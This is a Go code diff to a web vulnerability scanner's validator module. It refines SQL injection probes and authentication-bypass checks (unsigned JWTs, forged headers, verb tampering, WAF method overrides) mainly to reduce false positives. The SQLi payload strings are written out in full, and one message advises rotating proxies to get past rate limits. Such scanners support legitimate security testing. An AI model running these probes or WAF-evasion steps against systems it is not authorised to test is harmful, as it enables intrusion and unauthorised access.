@@ -3,6 +3,7 @@ package validators
 import (
 	"context"
 	"fmt"
+	"io"
 	"net/http"
 	"net/url"
 	"regexp"
@@ -21,6 +22,7 @@ var (
 	reTraversalPasswd   = regexp.MustCompile(`root:x:0:0:|daemon:x:1:1:|\[extensions\]|\[boot loader\]|cm9vdDp4OjA6MD`)
 	reMetaRedirect      = regexp.MustCompile(`(?is)<meta[^>]+http-equiv=["']?refresh["']?[^>]+url=([^"'>\s]+)`)
 	reJSRedirect        = regexp.MustCompile(`(?is)(?:window\.location|location\.href|location\.replace)\s*(?:=|\()\s*["']([^"']+)`)
+	reSoftAuthReject    = regexp.MustCompile(`(?i)("?(?:ok|success|authenticated|authorized)"?\s*:\s*false|"error"\s*:\s*"[^"]*(?:unauth|forbid|denied|login|token|expired|invalid)[^"]*"|<input[^>]+type=["']?password|\b(?:unauthorized|access\s+denied|please\s+log\s*in|authentication\s+required|invalid\s+token)\b)`)
 )
 
 func normalizeBodyForDiff(s string) string {
@@ -36,9 +38,18 @@ func RunSQLi(ctx context.Context, client *http.Client, targetURL, param, token s
 
 	// 1. Error-based & UNION syntax probes
 	baseHasErr := reSQLiSignature.MatchString(baseBody)
+	baseHadTok := containsToken(baseBody, token)
+	tokA, tokB := token, ""
+	if len(token) >= 2 {
+		tokA, tokB = token[:len(token)/2], token[len(token)/2:]
+	}
+	concatExpr := "'" + token + "'"
+	if tokB != "" {
+		concatExpr = "CONCAT('" + tokA + "','" + tokB + "')"
+	}
 	errPayloads := customPayloadsOf(spec, []string{
 		"'", "\"", "`", "' OR '1'='1", "\" OR \"1\"=\"1",
-		"1' AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT('" + token + "',0x3a,FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)-- ",
+		"1' AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(" + concatExpr + ",0x3a,FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)-- ",
 		"' UNION SELECT NULL,NULL-- ",
 		"' AND 1=CAST('" + token + "' AS INT)-- ",
 	})
@@ -56,12 +67,13 @@ func RunSQLi(ctx context.Context, client *http.Client, targetURL, param, token s
 		if isWAFBlockStatus(status) {
 			wafBlockedSQLi = true
 		}
-		hit := (!baseHasErr && reSQLiSignature.MatchString(body)) || containsToken(body, token)
+		evalTokenHit := !baseHadTok && containsToken(body, token) && !strings.Contains(body, inj) && !strings.Contains(body, url.QueryEscape(inj)) && !strings.Contains(body, "'"+token+"'")
+		hit := (!baseHasErr && reSQLiSignature.MatchString(body) && !strings.Contains(body, inj)) || evalTokenHit
 		probes = append(probes, ProbeResult{
 			Name:     "sqli_error",
 			Injected: inj,
 			Hit:      hit,
-			Detail:   verdictText(hit, "后端返回数据库语法报错或注入 token，确认 SQL 注入可行", "未触发数据库错误签名"),
+			Detail:   verdictText(hit, "后端返回数据库语法报错或求值注入 token，确认 SQL 注入可行", "未触发数据库错误签名"),
 		})
 		if hit {
 			return finalizeResultFlags(joinProbes("sqli", token, probes, ""), wafBlockedSQLi, rateLimitedSQLi)
@@ -81,7 +93,8 @@ func RunSQLi(ctx context.Context, client *http.Client, targetURL, param, token s
 			if st == http.StatusTooManyRequests {
 				rateLimitedSQLi = true
 			}
-			hit := (!baseHasErr && reSQLiSignature.MatchString(body)) || containsToken(body, token)
+			evalTokenHit := !baseHadTok && containsToken(body, token) && !strings.Contains(body, cand.Payload) && !strings.Contains(body, "'"+token+"'")
+			hit := (!baseHasErr && reSQLiSignature.MatchString(body) && !strings.Contains(body, cand.Payload)) || evalTokenHit
 			probes = append(probes, ProbeResult{
 				Name: "sqli_waf_bypass", Injected: cand.Payload, Hit: hit,
 				Detail: verdictText(hit, "WAF 自适应 SQLi 变体命中", "WAF 变体未命中"),
@@ -107,7 +120,7 @@ func RunSQLi(ctx context.Context, client *http.Client, targetURL, param, token s
 		if isWAFBlockStatus(stT) || isWAFBlockStatus(stF) {
 			wafBlockedSQLi = true
 		}
-		if eT == nil && eF == nil {
+		if eT == nil && eF == nil && !isWAFBlockStatus(stT) && !isWAFBlockStatus(stF) && stT != http.StatusTooManyRequests && stF != http.StatusTooManyRequests {
 			normBase := normalizeBodyForDiff(baseBody)
 			normTrue := normalizeBodyForDiff(bTrue)
 			normFalse := normalizeBodyForDiff(bFalse)
@@ -115,11 +128,22 @@ func RunSQLi(ctx context.Context, client *http.Client, targetURL, param, token s
 			normDiff := absDiff(len(normTrue), len(normFalse))
 			baseClose := absDiff(len(normTrue), len(normBase)) <= 48 || normTrue == normBase
 			hit := len(normBase) > 0 && baseClose && (normDiff >= 32 || (rawDiff >= 48 && absDiff(len(bTrue), len(baseBody)) <= 48)) && normTrue != normFalse
+			if hit {
+				// 2-of-2 replay verification to reject A/B tests, jitter, or transient blocks
+				stT2, bTrue2, _, _, eT2 := doSpecProbe(ctx, client, targetURL, param, pair[0], spec)
+				stF2, bFalse2, _, _, eF2 := doSpecProbe(ctx, client, targetURL, param, pair[1], spec)
+				if eT2 != nil || eF2 != nil || isWAFBlockStatus(stT2) || isWAFBlockStatus(stF2) || stT2 == http.StatusTooManyRequests || stF2 == http.StatusTooManyRequests {
+					hit = false
+				} else {
+					nt2, nf2 := normalizeBodyForDiff(bTrue2), normalizeBodyForDiff(bFalse2)
+					hit = nt2 == normTrue && nf2 == normFalse
+				}
+			}
 			probes = append(probes, ProbeResult{
 				Name:     "sqli_boolean_diff",
 				Injected: pair[0] + " vs " + pair[1],
 				Hit:      hit,
-				Detail:   verdictText(hit, "真假布尔条件产生显著确定性结构响应差异", "真假条件无显著响应差分"),
+				Detail:   verdictText(hit, "真假布尔条件 2/2 复测产生显著确定性结构响应差异", "真假条件无显著稳定响应差分"),
 			})
 			if hit {
 				return finalizeResultFlags(joinProbes("sqli", token, probes, "boolean-based differential"), wafBlockedSQLi, rateLimitedSQLi)
@@ -137,9 +161,18 @@ func RunSQLi(ctx context.Context, client *http.Client, targetURL, param, token s
 		if eT == nil && eF == nil && stT >= 200 && stT < 300 {
 			nt, nf := normalizeBodyForDiff(bTrue), normalizeBodyForDiff(bFalse)
 			hit := len(nt) > 0 && nt != nf && (absDiff(len(nt), len(nf)) >= 32 || stT != stF)
+			if hit {
+				stT2, bTrue2, _, _, eT2 := doSpecProbe(ctx, client, targetURL, param+"[$ne]", "__artex_miss_"+token, spec)
+				stF2, bFalse2, _, _, eF2 := doSpecProbe(ctx, client, targetURL, param+"[$eq]", "__artex_miss_"+token, spec)
+				if eT2 != nil || eF2 != nil || stT2 < 200 || stT2 >= 300 || isWAFBlockStatus(stF2) || stF2 == http.StatusTooManyRequests {
+					hit = false
+				} else {
+					hit = normalizeBodyForDiff(bTrue2) == nt && normalizeBodyForDiff(bFalse2) == nf
+				}
+			}
 			probes = append(probes, ProbeResult{
 				Name: "nosql_operator_diff", Injected: param + "[$ne] vs [$eq]", Hit: hit,
-				Detail: verdictText(hit, "NoSQL 操作符 ($ne/$eq) 产生确定性查询差分", "NoSQL 操作符无差分"),
+				Detail: verdictText(hit, "NoSQL 操作符 ($ne/$eq) 2/2 产生确定性查询差分", "NoSQL 操作符无稳定差分"),
 			})
 			if hit {
 				return finalizeResultFlags(joinProbes("sqli", token, probes, "nosql operator differential"), wafBlockedSQLi, rateLimitedSQLi)
@@ -445,7 +478,26 @@ func RunAuthBypass(ctx context.Context, client *http.Client, targetURL, param, t
 		return joinProbes("auth_bypass", token, probes, derr.Error())
 	}
 	baseCode := resp.StatusCode
+	baseBytes, _ := io.ReadAll(io.LimitReader(resp.Body, 32*1024))
 	_ = resp.Body.Close()
+	baseBody := string(baseBytes)
+	isAuthBypassHTTPProof := func(r *http.Response, probeMethod string) bool {
+		if r == nil || r.StatusCode < 200 || r.StatusCode >= 300 {
+			return false
+		}
+		b, _ := io.ReadAll(io.LimitReader(r.Body, 32*1024))
+		body := string(b)
+		if strings.EqualFold(probeMethod, http.MethodOptions) && len(strings.TrimSpace(body)) == 0 {
+			return false
+		}
+		if reSoftAuthReject.MatchString(body) {
+			return false
+		}
+		if len(strings.TrimSpace(baseBody)) > 0 && normalizeBodyForDiff(body) == normalizeBodyForDiff(baseBody) {
+			return false
+		}
+		return true
+	}
 	if baseCode == http.StatusTooManyRequests {
 		return finalizeResultFlags(joinProbes("auth_bypass", token, probes, "基准请求触发 429 限流，建议降速或轮换代理后复测"), true, true)
 	}
@@ -479,9 +531,9 @@ func RunAuthBypass(ctx context.Context, client *http.Client, targetURL, param, t
 		r2.Header.Set("Authorization", "Bearer "+nt.jwt)
 		resp2, err2 := client.Do(r2)
 		if err2 == nil {
-			_ = resp2.Body.Close()
 			trackAuthStatus(resp2.StatusCode)
-			hit := resp2.StatusCode >= 200 && resp2.StatusCode < 300
+			hit := isAuthBypassHTTPProof(resp2, method)
+			_ = resp2.Body.Close()
 			probes = append(probes, ProbeResult{
 				Name: nt.label, Injected: "Authorization: Bearer <" + nt.label + ">", Hit: hit,
 				Detail: verdictText(hit, "401/403 端点接受未签名 JWT 返回 2xx", "服务端拒绝未签名 JWT"),
@@ -495,9 +547,9 @@ func RunAuthBypass(ctx context.Context, client *http.Client, targetURL, param, t
 		if rCookie != nil {
 			rCookie.Header.Set("Cookie", fmt.Sprintf("token=%s; session=%s; jwt=%s", nt.jwt, nt.jwt, nt.jwt))
 			if respC, errC := client.Do(rCookie); errC == nil {
-				_ = respC.Body.Close()
 				trackAuthStatus(respC.StatusCode)
-				hitC := respC.StatusCode >= 200 && respC.StatusCode < 300
+				hitC := isAuthBypassHTTPProof(respC, method)
+				_ = respC.Body.Close()
 				probes = append(probes, ProbeResult{
 					Name: nt.label + "_cookie", Injected: "Cookie: jwt=<" + nt.label + ">", Hit: hitC,
 					Detail: verdictText(hitC, "Cookie 携带未签名 JWT 绕过 401/403", "Cookie 未接受未签名 JWT"),
@@ -535,8 +587,9 @@ func RunAuthBypass(ctx context.Context, client *http.Client, targetURL, param, t
 		r2.Header.Set(bh.hdr, bh.val)
 		resp2, err2 := client.Do(r2)
 		if err2 == nil {
+			trackAuthStatus(resp2.StatusCode)
+			hit := isAuthBypassHTTPProof(resp2, method)
 			_ = resp2.Body.Close()
-			hit := resp2.StatusCode >= 200 && resp2.StatusCode < 300
 			probes = append(probes, ProbeResult{
 				Name: bh.name, Injected: bh.hdr + ": " + bh.val, Hit: hit,
 				Detail: verdictText(hit, "头部伪造 "+bh.hdr+" 成功绕过 401/403", "头部伪造未绕过"),
@@ -559,8 +612,9 @@ func RunAuthBypass(ctx context.Context, client *http.Client, targetURL, param, t
 			r2, _ := http.NewRequestWithContext(ctx, method, normURL.String(), nil)
 			if r2 != nil {
 				if resp2, err2 := client.Do(r2); err2 == nil {
+					trackAuthStatus(resp2.StatusCode)
+					hit := isAuthBypassHTTPProof(resp2, method)
 					_ = resp2.Body.Close()
-					hit := resp2.StatusCode >= 200 && resp2.StatusCode < 300
 					probes = append(probes, ProbeResult{
 						Name: "path_norm_bypass", Injected: normURL.Path, Hit: hit,
 						Detail: verdictText(hit, "路径归一化解析差异绕过鉴权", "路径解析差异未绕过"),
@@ -577,8 +631,9 @@ func RunAuthBypass(ctx context.Context, client *http.Client, targetURL, param, t
 			r2, _ := http.NewRequestWithContext(ctx, verb, targetURL, nil)
 			if r2 != nil {
 				if resp2, err2 := client.Do(r2); err2 == nil {
+					trackAuthStatus(resp2.StatusCode)
+					hit := isAuthBypassHTTPProof(resp2, verb)
 					_ = resp2.Body.Close()
-					hit := resp2.StatusCode >= 200 && resp2.StatusCode < 300
 					probes = append(probes, ProbeResult{
 						Name: "verb_tampering", Injected: verb, Hit: hit,
 						Detail: verdictText(hit, "HTTP 方法篡改 "+verb+" 绕过鉴权返回 2xx", "方法篡改未绕过"),
@@ -598,8 +653,9 @@ func RunAuthBypass(ctx context.Context, client *http.Client, targetURL, param, t
 			}
 			r2.Header.Set("Authorization", "Bearer "+strings.TrimPrefix(tok, "Bearer "))
 			if resp2, err2 := client.Do(r2); err2 == nil {
+				trackAuthStatus(resp2.StatusCode)
+				hit := isAuthBypassHTTPProof(resp2, method)
 				_ = resp2.Body.Close()
-				hit := resp2.StatusCode >= 200 && resp2.StatusCode < 300
 				probes = append(probes, ProbeResult{
 					Name: "custom_auth_bypass", Injected: tok, Hit: hit,
 					Detail: verdictText(hit, "自定义认证绕过载荷返回 2xx", "未绕过"),
@@ -618,9 +674,9 @@ func RunAuthBypass(ctx context.Context, client *http.Client, targetURL, param, t
 				r2.Header.Set("X-HTTP-Method-Override", altVerb)
 				r2.Header.Set("X-Originating-IP", "127.0.0.1")
 				if resp2, err2 := client.Do(r2); err2 == nil {
-					_ = resp2.Body.Close()
 					trackAuthStatus(resp2.StatusCode)
-					hit := resp2.StatusCode >= 200 && resp2.StatusCode < 300
+					hit := isAuthBypassHTTPProof(resp2, http.MethodPost)
+					_ = resp2.Body.Close()
 					probes = append(probes, ProbeResult{
 						Name: "waf_acl_override_" + altVerb, Injected: "X-HTTP-Method-Override: " + altVerb, Hit: hit,
 						Detail: verdictText(hit, "WAF/ACL 方法覆写绕过成功", "未绕过"),
